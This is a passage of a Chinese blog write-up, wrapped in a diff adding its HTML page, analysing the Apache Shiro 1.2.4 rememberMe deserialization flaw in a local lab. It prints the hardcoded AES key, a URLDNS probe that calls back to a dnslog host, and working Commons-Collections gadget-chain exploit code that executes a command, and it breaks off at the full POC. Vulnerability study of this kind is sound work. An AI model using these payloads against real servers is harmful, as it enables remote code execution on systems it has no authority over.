@@ -1,0 +1,495 @@
+<!doctype html>
+<html lang="zh-CN" data-theme="light">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>shiro 550 · 月笔记</title>
+<meta name="description" content="Shiro是一个强大的安全框架，提供了认证、授权、会话管理、加密等功能。 shiro的原理比较简单，为了让浏览器重启后用户不丢失登录状态，Shiro支持将持久化信息序列化并加密后保存在Cookie的rememberMe字段中，下次读取时进行解密并反序列化。但是在shiro1.2.4版本之前内置了一个默认且固定的加密Key，导致攻击者可以伪…">
+<meta property="og:title" content="shiro 550 · 月笔记">
+<meta property="og:description" content="Shiro是一个强大的安全框架，提供了认证、授权、会话管理、加密等功能。 shiro的原理比较简单，为了让浏览器重启后用户不丢失登录状态，Shiro支持将持久化信息序列化并加密后保存在Cookie的rememberMe字段中，下次读取时进行解密并反序列化。但是在shiro1.2.4版本之前内置了一个默认且固定的加密Key，导致攻击者可以伪…">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="月笔记">
+<meta property="og:url" content="https://movon-ava.github.io/moon.github.io/notes/gg4h2q1ft7xydwqs.html">
+<link rel="canonical" href="https://movon-ava.github.io/moon.github.io/notes/gg4h2q1ft7xydwqs.html">
+<meta name="theme-color" content="#f4f7ff" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0d1128" media="(prefers-color-scheme: dark)">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Cdefs%3E%3ClinearGradient id='g' x1='0' y1='0' x2='1' y2='1'%3E%3Cstop offset='0' stop-color='%233aa9f0'/%3E%3Cstop offset='1' stop-color='%23ff7fb0'/%3E%3C/linearGradient%3E%3C/defs%3E%3Crect width='32' height='32' rx='9' fill='url(%23g)'/%3E%3Cpath d='M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z' fill='%23121a33'/%3E%3Cpath d='M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z' fill='%23121a33'/%3E%3Ccircle cx='13.1' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='18.9' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='13.1' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Ccircle cx='18.9' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Cpath d='M16 20.6l.9 1.1-.9 1.1-.9-1.1z' fill='%23ff9cc0'/%3E%3C/svg%3E">
+<script>try{var de=document.documentElement;de.classList.add("js");if(/[?&]motion=off/.test(location.search))de.classList.add("no-motion");var q=(location.search.match(/[?&]theme=(dark|light)/)||[])[1];var t=q||localStorage.getItem('dsh-theme');if(t!=='dark'&&t!=='light'){t=window.matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light';}document.documentElement.dataset.theme=t;}catch(e){}</script>
+<link rel="stylesheet" href="../assets/style.css">
+<script>window.__ROOT__="../";window.__SITE__={"title": "月笔记"};</script>
+</head>
+<body class="page-post">
+<div class="scroll-progress" id="scrollProgress"></div>
+<header class="nav" id="siteNav">
+  <a class="brand" href="../index.html" aria-label="回到首页">
+    <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+    <span class="brand-text"><b>月笔记</b><i>moonlight · notes</i></span>
+  </a>
+  <nav class="nav-links"><a href="../index.html">首页</a><a href="../notes/index.html" class="active">全部笔记</a><a href="../about.html">关于</a></nav>
+  <div class="nav-actions">
+    <button class="icon-btn" id="searchBtn" type="button" aria-label="搜索" title="搜索 (Ctrl / ⌘ + K)"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></button>
+    <button class="icon-btn" id="themeBtn" type="button" aria-label="切换深浅色" title="切换深浅色">
+      <span class="icon-sun"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"><circle cx="12" cy="12" r="4.2"/><path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.4 5.4l1.6 1.6M17 17l1.6 1.6M18.6 5.4L17 7M7 17l-1.6 1.6"/></svg></span><span class="icon-moon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M20 14.5A8.2 8.2 0 0 1 9.5 4a8.4 8.4 0 1 0 10.5 10.5z"/></svg></span>
+    </button>
+  </div>
+</header>
+<main class="site-main">
+<article class="article" id="top">
+  <div class="article-head">
+    <nav class="crumbs" aria-label="面包屑">
+      <a href="../index.html">首页</a><span>/</span>
+      <a href="index.html?cat=漏洞研究">漏洞研究</a>
+      <span>/</span><span class="crumb-current">漏洞研究 / 组件 / shiro</span>
+    </nav>
+    <h1>shiro 550</h1>
+    <div class="article-meta">
+      <span>2026-07-10</span><span class="dot">·</span>
+      <span>1.5 万字</span><span class="dot">·</span>
+      <span>约 33 分钟</span>
+      <a class="source" href="https://www.yuque.com/jiangyueshi-xoot8/eptvim/gg4h2q1ft7xydwqs" target="_blank" rel="noopener noreferrer">语雀原文 ↗</a>
+    </div>
+  </div>
+  <div class="article-body" id="articleBody">
+<p>Shiro是一个强大的安全框架，提供了认证、授权、会话管理、加密等功能。</p>
+<p>shiro的原理比较简单，为了让浏览器重启后用户不丢失登录状态，Shiro支持将持久化信息序列化并加密后保存在Cookie的rememberMe字段中，下次读取时进行解密并反序列化。但是在shiro1.2.4版本之前内置了一个默认且固定的加密Key，导致攻击者可以伪造任意的rememberMe Cookie，进而触发反序列化漏洞</p>
+<h1 id="环境配置">环境配置<a class="anchor" href="#环境配置" aria-hidden="true">#</a></h1>
+<h2 id="shiro环境配置">shiro环境配置<a class="anchor" href="#shiro环境配置" aria-hidden="true">#</a></h2>
+<p>shiro环境使用的是P牛简化的一个shiro项目</p>
+<p><a href="https://github.com/phith0n/JavaThings/tree/master?tab=readme-ov-file" target="_blank" rel="noopener noreferrer">GitHub - phith0n/JavaThings: Share Things Related to Java - Java安全漫谈笔记相关内容</a></p>
+<p>导入IDEA，添加tomcat，运行访问http://localhost:8080/login.jsp</p>
+<p>账号密码：root/secret</p>
+<h2 id="poc依赖">POC依赖<a class="anchor" href="#poc依赖" aria-hidden="true">#</a></h2>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">&lt;dependency&gt;
+            &lt;groupId&gt;org.apache.shiro&lt;/groupId&gt;
+            &lt;artifactId&gt;shiro-core&lt;/artifactId&gt;
+            &lt;version&gt;1.2.4&lt;/version&gt;
+        &lt;/dependency&gt;
+        &lt;dependency&gt;
+            &lt;groupId&gt;org.apache.shiro&lt;/groupId&gt;
+            &lt;artifactId&gt;shiro-web&lt;/artifactId&gt;
+            &lt;version&gt;1.2.4&lt;/version&gt;
+        &lt;/dependency&gt;
+
+        &lt;dependency&gt;
+            &lt;groupId&gt;javax.servlet&lt;/groupId&gt;
+            &lt;artifactId&gt;javax.servlet-api&lt;/artifactId&gt;
+            &lt;version&gt;3.1.0&lt;/version&gt;
+            &lt;scope&gt;provided&lt;/scope&gt;
+        &lt;/dependency&gt;
+
+        &lt;dependency&gt;
+            &lt;groupId&gt;javax.servlet.jsp&lt;/groupId&gt;
+            &lt;artifactId&gt;jsp-api&lt;/artifactId&gt;
+            &lt;version&gt;2.2&lt;/version&gt;
+            &lt;scope&gt;provided&lt;/scope&gt;
+        &lt;/dependency&gt;
+
+        &lt;!-- https://mvnrepository.com/artifact/commons-collections/commons-collections --&gt;
+        &lt;dependency&gt;
+            &lt;groupId&gt;commons-collections&lt;/groupId&gt;
+            &lt;artifactId&gt;commons-collections&lt;/artifactId&gt;
+            &lt;version&gt;3.2.1&lt;/version&gt;
+        &lt;/dependency&gt;
+        &lt;!-- https://mvnrepository.com/artifact/commons-logging/commons-logging --&gt;
+        &lt;dependency&gt;
+            &lt;groupId&gt;commons-logging&lt;/groupId&gt;
+            &lt;artifactId&gt;commons-logging&lt;/artifactId&gt;
+            &lt;version&gt;1.2&lt;/version&gt;
+        &lt;/dependency&gt;
+        &lt;dependency&gt;
+            &lt;groupId&gt;org.slf4j&lt;/groupId&gt;
+            &lt;artifactId&gt;slf4j-api&lt;/artifactId&gt;
+            &lt;version&gt;1.7.30&lt;/version&gt;
+        &lt;/dependency&gt;
+        &lt;dependency&gt;
+            &lt;groupId&gt;org.slf4j&lt;/groupId&gt;
+            &lt;artifactId&gt;slf4j-simple&lt;/artifactId&gt;
+            &lt;version&gt;1.7.30&lt;/version&gt;
+        &lt;/dependency&gt;</code></pre></figure>
+<h1 id="漏洞分析">漏洞分析<a class="anchor" href="#漏洞分析" aria-hidden="true">#</a></h1>
+<p>Shiro1.2.4及之前的版本中，AES加密的秘钥默认硬编码在代码里的（kPH+bIxk5D2deZiIxcaaaA==），1.2.4的官方版本以上要求开发者自己设置，如果没有设置，则会动态生成<img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774875229095-7483761a-50cf-4c6c-bd72-3f96a097711e.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>可以发现，Cookie的RememberMe字段明显是经过了某种加密的。我们需要去分析它的加密过程，从而可以人为构造恶意的Cookie参数</p>
+<h2 id="解密过程">解密过程<a class="anchor" href="#解密过程" aria-hidden="true">#</a></h2>
+<p>我们通过全局搜索去找Shiro包中和Cookie有关的类</p>
+<p>最终找到&lt;font style="color:#080808;background-color:#ffffff;"&gt;CookieRememberMeManager类，并且在getRememberedSerializedIdentity()方法中可以找到处理cookie的相关逻辑&lt;/font&gt;</p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">    protected byte[] getRememberedSerializedIdentity(SubjectContext subjectContext) {
+        if (!WebUtils.isHttp(subjectContext)) {
+            if (log.isDebugEnabled()) {
+                String msg = &quot;SubjectContext argument is not an HTTP-aware instance.  This is required to obtain a servlet request and response in order to retrieve the rememberMe cookie. Returning immediately and ignoring rememberMe operation.&quot;;
+                log.debug(msg);
+            }
+
+            return null;
+        } else {
+            WebSubjectContext wsc = (WebSubjectContext)subjectContext;
+            if (this.isIdentityRemoved(wsc)) {
+                return null;
+            } else {
+                HttpServletRequest request = WebUtils.getHttpRequest(wsc);
+                HttpServletResponse response = WebUtils.getHttpResponse(wsc);
+                String base64 = this.getCookie().readValue(request, response);
+                if (&quot;deleteMe&quot;.equals(base64)) {
+                    return null;
+                } else if (base64 != null) {
+                    base64 = this.ensurePadding(base64);
+                    if (log.isTraceEnabled()) {
+                        log.trace(&quot;Acquired Base64 encoded identity [&quot; + base64 + &quot;]&quot;);
+                    }
+
+                    byte[] decoded = Base64.decode(base64);
+                    if (log.isTraceEnabled()) {
+                        log.trace(&quot;Base64 decoded byte array length: &quot; + (decoded != null ? decoded.length : 0) + &quot; bytes.&quot;);
+                    }
+
+                    return decoded;
+                } else {
+                    return null;
+                }
+            }
+        }
+    }</code></pre></figure>
+<p>这里&lt;font style="color:rgb(80, 80, 92);"&gt;先判断是否为 HTTP 请求，如果是的话，获取 cookie 中 rememberMe 的值，然后判断是否是 deleteMe，不是则判断是否是符合 base64 的编码长度，然后再对其进行 base64 解码，将解码结果返回。&lt;/font&gt;</p>
+<font style="color:rgb(80, 80, 92);">逆向寻找有谁调用了</font><font style="color:#080808;background-color:#ffffff;">getRememberedSerializedIdentity()方法</font>
+<font style="color:#080808;background-color:#ffffff;">最终找到了AbstractRememberMeManager接口的AbstractRememberMeManager()方法</font>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">    public PrincipalCollection getRememberedPrincipals(SubjectContext subjectContext) {
+        PrincipalCollection principals = null;
+
+        try {
+            byte[] bytes = this.getRememberedSerializedIdentity(subjectContext);
+            if (bytes != null &amp;&amp; bytes.length &gt; 0) {
+                principals = this.convertBytesToPrincipals(bytes, subjectContext);
+            }
+        } catch (RuntimeException var4) {
+            RuntimeException re = var4;
+            principals = this.onRememberedPrincipalFailure(re, subjectContext);
+        }
+
+        return principals;
+    }</code></pre></figure>
+<p>在&lt;font style="color:#080808;background-color:#ffffff;"&gt;getRememberedPrincipals()方法中，通过getRememberedSerializedIdentity()方法将请求中的Cookie拿出来，然后通过convertBytesToPrincipals()方法转换成认证信息，在convertBytesToPrincipals()方法中其会对Cookie进行decrypt解密和deserialize反序列化&lt;/font&gt;</p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">    protected PrincipalCollection convertBytesToPrincipals(byte[] bytes, SubjectContext subjectContext) {
+        if (this.getCipherService() != null) {
+            bytes = this.decrypt(bytes);
+        }
+
+        return this.deserialize(bytes);
+    }</code></pre></figure>
+<h3 id="ltfont-stylecolor080808background-colorffffffgtdecrypt解密ltfontgt">&lt;font style="color:#080808;background-color:#ffffff;"&gt;decrypt解密&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolor080808background-colorffffffgtdecrypt解密ltfontgt" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">    protected byte[] decrypt(byte[] encrypted) {
+        byte[] serialized = encrypted;
+        CipherService cipherService = this.getCipherService();
+        if (cipherService != null) {
+            ByteSource byteSource = cipherService.decrypt(encrypted, this.getDecryptionCipherKey());
+            serialized = byteSource.getBytes();
+        }
+
+        return serialized;
+    }</code></pre></figure>
+<p>先获取了秘钥服务，也就是实现了AOP的实现类，再通过秘钥服务的decrypt方法进行解密</p>
+<p>decrypt方法接收一个加密数组和秘钥key，说明这是一个对称加密</p>
+<p>跟进传入的&lt;font style="color:#080808;background-color:#ffffff;"&gt;getDecryptionCipherKey&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774936654331-890a9b81-9000-437a-aa89-2e12d2f5a722.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>发现通过&lt;font style="color:#080808;background-color:#ffffff;"&gt;setDecryptionCipherKey方法进行复制，继续跟进&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774937024914-5aaa35b0-d3f6-4814-b362-8671ed68e4f5.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774937044474-52a0eae7-2ce9-4166-a50c-ecf9530f8481.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>最终可以发现Shiro进行Cookie加密的AES算法的秘钥是一个常量值：&lt;font style="color:#080808;background-color:#ffffff;"&gt;kPH+bIxk5D2deZiIxcaaaA==&lt;/font&gt;</p>
+<h3 id="ltfont-stylecolor080808background-colorffffffgtdeserialize反序列化ltfontgt">&lt;font style="color:#080808;background-color:#ffffff;"&gt;deserialize反序列化&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolor080808background-colorffffffgtdeserialize反序列化ltfontgt" aria-hidden="true">#</a></h3>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774937636541-e3221b0c-dbdf-4415-9d35-05c3f900c88f.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>回到解密之后的反序列化分析</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774938146514-0b140ad5-a5f3-40bc-ac0b-558ebc38968c.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>deserialize会调用serialize接口的deserialize方法，默认情况下会调用DefaultSerialize类中deserialize方法，最终调用了readObject方法，所以DefaultSerialize类是一个很好的入口类</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774938119844-68120582-bee9-4241-8656-9aa1788cac1b.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="加密过程">加密过程<a class="anchor" href="#加密过程" aria-hidden="true">#</a></h2>
+<p>通过断点调试去分析Cookie属性的加密过程</p>
+<p>先在&lt;font style="color:#080808;background-color:#ffffff;"&gt;AbstractRememberMeManager接口中的rememberIdentity方法上打个断点&lt;/font&gt;</p>
+<font style="color:#080808;background-color:#ffffff;">正常进行登录，开始调试</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774938712051-42f31039-4749-47b5-8823-1a3c20b9946e.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>F7跟进</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774938794383-e087eaeb-b010-4197-9b2c-dde5f60c8b52.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>进入&lt;font style="color:#080808;background-color:#ffffff;"&gt;convertPrincipalsToBytes()方法，这个方法和解密过程中的&lt;/font&gt;&lt;font style="color:rgb(83, 83, 96);background-color:rgb(242, 242, 242);"&gt;convertBytesToPrincipals()&lt;/font&gt;&lt;font style="color:rgb(83, 83, 96);"&gt;，只是将解密变成了加密，将反序列化变成了序列化&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774938919402-cc611a59-1698-4bec-8b68-1dce5e1d0a3a.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>先跟进序列化方法</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774938948151-80071dc3-bf82-4589-9a53-7a47625b8d59.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>调用了Serialize接口的serialize方法，默认依旧是DefaultSerialize类中序列化方法</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774939015833-564956d6-8825-4b7e-ac50-76b2b066c7ec.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>继续回来看加密方法</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774939061158-4067d9ba-a403-4637-8174-e7b160e72468.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>通过秘钥服务对序列化数据进行加密，通过&lt;font style="color:#080808;background-color:#ffffff;"&gt;getEncryptionCipherKey()方法获取秘钥&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774939177501-82cece92-6a23-4866-81f6-2b1859268291.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>最终会将通过AES加密后的Cookie拿去进行Base64编码</p>
+<h1 id="漏洞利用">漏洞利用<a class="anchor" href="#漏洞利用" aria-hidden="true">#</a></h1>
+<h2 id="urldns链利用">URLDNS链利用<a class="anchor" href="#urldns链利用" aria-hidden="true">#</a></h2>
+<p>URLDNS链不依赖Commons Collections包，所以一般用于探测是否存在漏洞</p>
+<p>根据漏洞分析可以得知，我们需要将利用链进行AES加密，然后替换掉Cookie中的RememberMe的值</p>
+<ul><li>构造一个URLDNS链</li></ul>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">        URL url = new URL(&quot;http://3d14ceec.log.dnslog.pp.ua.&quot;);
+        Class&lt;? extends URL&gt; clazz = url.getClass();
+        HashMap&lt;URL, Integer&gt; hashMap = new HashMap&lt;&gt;();
+        Field hashCodeField = clazz.getDeclaredField(&quot;hashCode&quot;);
+        hashCodeField.setAccessible(true);
+        hashCodeField.set(url, 1234);
+        hashMap.put(url, 1);
+        hashCodeField.set(url,-1);
+        String payload = ccTest.serial(hashMap);
+//        ccTest.unserial(payload);</code></pre></figure>
+<p>序列化之后我们将得到的序列化字符串进行AES加密</p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">byte[] serial = Base64.getDecoder().decode(payload);
+        byte[] key = Base64.getDecoder().decode(&quot;kPH+bIxk5D2deZiIxcaaaA==&quot;);
+        ByteSource rememberMe = aes.encrypt(serial, key);
+        System.out.println(rememberMe);</code></pre></figure>
+<p>将生成的RememberMe字段替换掉Cookie中的RememberMe，再将JSESSIONID删除，因为存在JSESSIONID会忽略RememberMe</p>
+<p>修改完发包之后我们就可以收到dns请求了</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774942821276-7b05b78d-ce3b-4668-84e0-3119f347c8b3.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="cc2结合cc6链利用">cc2结合cc6链利用<a class="anchor" href="#cc2结合cc6链利用" aria-hidden="true">#</a></h2>
+<h3 id="利用链分析">利用链分析<a class="anchor" href="#利用链分析" aria-hidden="true">#</a></h3>
+<p>如果登录时勾选remember me，则登录成功后，请求头中会包含一个带有rememberMe字段的Cookie</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774160138190-28270d72-6be8-4718-83d8-2042d474b5bf.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><strong>注意：</strong>&lt;font style="color:#DF2A3F;"&gt;后续实验中需要将JESSIONID字段删除&lt;/font&gt;</p>
+<p>之后利用cc6链构造一个payload，使用shiro默认的key进行加密，密文作为rememberMe的Cookie发送给服务端</p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">package moon5.fun;
+
+import org.apache.commons.collections.Transformer;
+import org.apache.commons.collections.functors.ChainedTransformer;
+import org.apache.commons.collections.functors.ConstantTransformer;
+import org.apache.commons.collections.functors.InvokerTransformer;
+import org.apache.commons.collections.keyvalue.TiedMapEntry;
+import org.apache.commons.collections.map.LazyMap;
+import org.apache.shiro.crypto.AesCipherService;
+import org.apache.shiro.util.ByteSource;
+
+import java.lang.reflect.Field;
+import java.util.Base64;
+import java.util.HashMap;
+import java.util.Map;
+import java.util.Set;
+
+public class Test {
+
+    public static void main(String[] args) throws Exception {
+
+        Transformer[] transformers = new Transformer[] {
+                new ConstantTransformer(Runtime.class),
+                new InvokerTransformer(
+                        &quot;getMethod&quot;,
+                        new Class[]{String.class, Class[].class},
+                        new Object[]{&quot;getRuntime&quot;, null}
+                ),
+                new InvokerTransformer(
+                        &quot;invoke&quot;,
+                        new Class[]{Object.class, Object[].class},
+                        new Object[]{null, null}
+                ),
+                new InvokerTransformer(
+                        &quot;exec&quot;,
+                        new Class[]{String[].class},
+                        new Object[]{new String[] {
+                                &quot;calc&quot;
+                        }}
+                )
+        };
+
+        ChainedTransformer chainedTransformer = new ChainedTransformer(transformers);
+        HashMap&lt;Object, Object&gt; hashMap = new HashMap&lt;&gt;();
+        Map lazyMap = LazyMap.decorate(hashMap, new ConstantTransformer(&quot;111&quot;));
+        HashMap&lt;Object, Object&gt; hashMap2 = new HashMap&lt;&gt;();
+        TiedMapEntry tiedMapEntry = new TiedMapEntry(lazyMap, &quot;aaa&quot;);
+        hashMap2.put(tiedMapEntry, &quot;test&quot;);
+        lazyMap.clear();
+        setValue(lazyMap, &quot;factory&quot;, chainedTransformer);
+        String payload = ccTest.serial(hashMap2);
+//        ccTest.unserial(payload);
+
+        //加密payload
+        AesCipherService aes = new AesCipherService();
+        byte[] payloads = Base64.getDecoder().decode(payload);
+        byte[] key = Base64.getDecoder().decode(&quot;kPH+bIxk5D2deZiIxcaaaA==&quot;);
+        ByteSource encrypt = aes.encrypt(payloads, key);
+        System.out.println(encrypt);
+
+    }
+
+    private static void setValue(Object o, String fieldName, Object value) throws Exception {
+        Class&lt;?&gt; clazz = o.getClass();
+        Field field = clazz.getDeclaredField(fieldName);
+        field.setAccessible(true);
+        field.set(o, value);
+    }
+}</code></pre></figure>
+<p>将加密后的序列化payload填入rememberMe 字段中发送给服务端</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774161475931-5cf0e37e-f520-4937-89a2-b4a3c37f9358.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>观察服务端报错日志</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774161537822-388dd346-0cdb-4575-97f1-fef81b7d4101.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>跟进异常栈</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774161654949-3abcd26b-7370-434c-8085-e73b01798011.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>可以看到这是一个&lt;font style="color:#080808;background-color:#ffffff;"&gt;ObjectInputStream类的子类，并且重写了resolveClass方法，resolveClass是反序列化中用来查找类的方法，读取序列化流的时候，读到一个字符串形式的类名，需要通过这个方法来找到对应的Class对象&lt;/font&gt;</p>
+<p><strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;ObjectinputStream类中的resolveClass方法：&lt;/font&gt;</strong></p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">    protected Class&lt;?&gt; resolveClass(ObjectStreamClass desc)
+        throws IOException, ClassNotFoundException
+    {
+        String name = desc.getName();
+        try {
+            return Class.forName(name, false, latestUserDefinedLoader());
+        } catch (ClassNotFoundException ex) {
+            Class&lt;?&gt; cl = primClasses.get(name);
+            if (cl != null) {
+                return cl;
+            } else {
+                throw ex;
+            }
+        }
+    }</code></pre></figure>
+<font style="color:#080808;background-color:#ffffff;">ClassResolvingObjectInputStream中resolveClass用的是ClassUtils.forName，如果反序列化流中有非JDK原生的数组，则会出现无法加载类的错误，而cc6链中用到了Transformer数组</font>
+<h3 id="ltfont-stylecolor080808background-colorffffffgt构造无数组反序列化链ltfontgt">&lt;font style="color:#080808;background-color:#ffffff;"&gt;构造无数组反序列化链&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolor080808background-colorffffffgt构造无数组反序列化链ltfontgt" aria-hidden="true">#</a></h3>
+<p>我们可以通过cc2链中TemplatesImpl来构造恶意执行链，再通过Invokertransformer来调用TemImpl#newTransformer方法：</p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">TemplatesImpl templates = new TemplatesImpl();
+setValue(templates, &quot;_name&quot;, &quot;test&quot;);
+setValue(templates, &quot;_tfactory&quot;, new TransformerFactoryImpl());
+JavaClass calc = new ClassParser(Calc.class.getResourceAsStream(&quot;Calc.class&quot;), &quot;Calc&quot;).parse();
+byte[][] byteCodes = {calc.getBytes()};
+setValue(templates, &quot;_bytecodes&quot;, byteCodes);
+
+Transformer[] transformers = new Transformer[] {
+        new ConstantTransformer(templates),
+        new InvokerTransformer(&quot;newTransformer&quot;,null, null)
+};
+
+ChainedTransformer chainedTransformer = new ChainedTransformer(transformers);
+chainedTransformer.transform(&quot;test&quot;);</code></pre></figure>
+<p>但这样依旧需要用到数组，不过我们可以和cc6进行结合，利用cc6的TiedMapEntry#getValue()方法调用LazyMap.get(key)</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774163148949-d7b2214a-39ee-4bcd-9b87-2eb5f118e041.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774163161096-c6868273-4b20-4dad-953b-f397132fc13d.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>可以发现这个lazyMap#get方法的参数key会被传递进transform，也就是说我们完全可以不需要ConstantTransformer，可以通过lazyMap#get方法来传递对象</p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">InvokerTransformer invokerTransformer = new InvokerTransformer(&quot;newTransformer&quot;, null, null);
+invokerTransformer.transform(templates);</code></pre></figure>
+<p>接下来我们只需要将cc2和cc6结合下，将TiedMapEntry的key值改成TemplatesImpl即可</p>
+<h3 id="完整poc">完整POC<a class="anchor" href="#完整poc" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">package moon5.fun;
+
+import com.sun.org.apache.bcel.internal.classfile.ClassParser;
